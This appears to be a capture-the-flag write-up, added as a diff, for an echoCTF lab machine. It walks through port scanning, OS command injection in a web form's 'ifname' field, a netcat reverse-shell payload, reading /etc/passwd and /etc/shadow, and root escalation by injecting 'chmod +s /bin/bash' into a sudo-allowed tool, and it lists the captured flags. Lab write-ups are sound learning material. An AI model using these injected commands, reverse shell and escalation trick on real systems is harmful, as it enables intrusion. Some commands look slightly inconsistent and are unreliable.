@@ -1,0 +1,120 @@
+BADWIDTH FLAGS(2:syste, root) IP:10.0.1.1
+
+First scanning
+$ sudo nmap -sS -p- -T4 10.0.1.1
+Starting Nmap 7.993 ( https://nmap.org ) at 2026-12-06 08:58 +0800
+Nmap scan report for 10.0.1.1
+Host is up (0.24s latency).
+Not shown: 65534 closed tcp ports (reset)
+PORT     STATE SERVICE
+1337/tcp open  waste
+
+
+rustscan -a 10.0.1.1
+Open 10.0.1.1:1337
+
+
+found a port using 1337 which is a website
+
+
+-p <ports> : scan only a specific port.
+-sCV : combines the options -sC and -sV.
+-sC : equivalent to -script=default.
+-sV : Probe open ports to determine service/version info.
+-n : Never do DNS resolution.
+-v : increase verbosity level.
+-oN <file> : output scan in normal format.
+
+
+----------------------------------------------------
+
+Using a curl to get the response
+$ curl http://10.0.1.1
+# Post a network interface (ifname) to display bandwidth utilization
+
+Then I try to add a POST
+$ curl -X POST http://10.0.1.1:1337 \
+--data-urlencode 'ifname'
+# Used interface
+$ curl -X POST http://10.0.1.1:1337 \
+--data-urlencode 'ifname=tun0'
+# Used interface tun0
+
+so in here suspected that this is a os command injection so we use a listener
+
+setting up the listener
+$ sudo tcpdump -i tun0 icmp
+# so now it's listening
+$ curl -X POST http://10.0.1.1:1337 \
+--data-urlencode 'ifname=ping -c4 10.10.0.19'
+#listening on tun0, link-type RAW (Raw IPv4/IPv6), snapshot length 262144 bytes
+18:30:02.770061 IP 10.0.1.2 > archlinux: ICMP echo request, id 259, seq 1, length 64
+18:30:02.770117 IP archlinux > 10.0.1.2: ICMP echo reply, id 259, seq 1, length 64
+18:30:03.777876 IP 10.0.1.2 > archlinux: ICMP echo request, id 259, seq 2, length 64
+18:30:03.777931 IP archlinux > 10.0.1.2: ICMP echo reply, id 259, seq 2, length 64
+18:30:04.786705 IP 10.0.1.2 > archlinux: ICMP echo request, id 259, seq 3, length 64
+18:30:04.786777 IP archlinux > 10.0.1.2: ICMP echo reply, id 259, seq 3, length 64
+18:30:05.786303 IP 10.0.1.2 > archlinux: ICMP echo request, id 259, seq 4, length 64
+18:30:05.786349 IP archlinux > 10.0.1.2: ICMP echo reply, id 259, seq 4, length 64 	THIS IS confirmed os command injection
+
+ 
+I am confused for a very long time why I can't connect to the port 80 through the vpn of echoctf
+I for got to allow the ports to connect to all so I use this command:
+$ sudo ufw allow 80/tcp
+$ sudo ufw allow 443/tcp
+$ sudo ufw status
+# now the ports is now running and not blocking some request
+
+Now I want to use reverse shell technique to manipulate the cmd of the server
+$ nc -nlvp 443		#Attacker
+$ curl -X POST http://10.0.1.1/ -d 'ifname=;nc -e bin/bash 10.0.1.1 443;'	# and for the victim
+# Now successfully connected
+
+Found a file in /app
+$ sudo nc -nvlp 443
+Listening on 0.0.0.0 443
+Connection received on 10.0.1.2 45694
+ls
+index.js
+node_modules
+package-lock.json
+package.json
+
+Now there is a flag in /etc/passwd
+$ cat /etc/passwd
+sshd:x:106:65534::/run/sshd:/usr/sbin/nologin
+ETSCTF:x:1001:65534:ETSCTF_7320022d4745ba6893a6d0e8e8f52207:/home/ETSCTF:/bin/bash
+
+Trying to access the root but it returns to permission denied:
+$ script /dev/null -qc bash
+# bash: /root/.bashrc: Permission denied
+
+Now trying the command to get to the terminal in ETSCTF
+$ stty raw -echo; fg
+stty raw -echo; fg
+bash: fg: current: no such job
+ETSCTF@badwidth:/app$
+
+when using sudo -l it will exposed the vulnerability of n158 so we gonna use this command to
+leaving a backdoor wide open for anyone
+ETSCTF@badwidth:/app$ sudo /usr/local/bin/n158 init --name ".';chmod +s /bin/bash;#"
+h;#" /usr/local/bin/n158 init --name ".';chmod +s /bin/bash
+Setting up project
+Installing dependencies
+Starting server
+ETSCTF@badwidth:/app
+
+now we gonna convert this to base using this command:
+$ bash -p
+bash-5.0#
+
+So now we have an access in the root because we have the same privilege in root
+bash-5.0# cat /etc/shadow
+# messagebus:*:19252:0:99999:7:::
+Debian-exim:!:19252:0:99999:7:::
+sshd:*:19252:0:99999:7:::
+ETSCTF:ETSCTF_0849160a9e54a9bd3a4e30780cac38e0:19606:0:99999:7:::
+
+and now for the last one is root to capture the flag using this command:
+bash-5.0# ls -la /root
+# ETSCTF_604959781b19522c714aa648d6f1a634
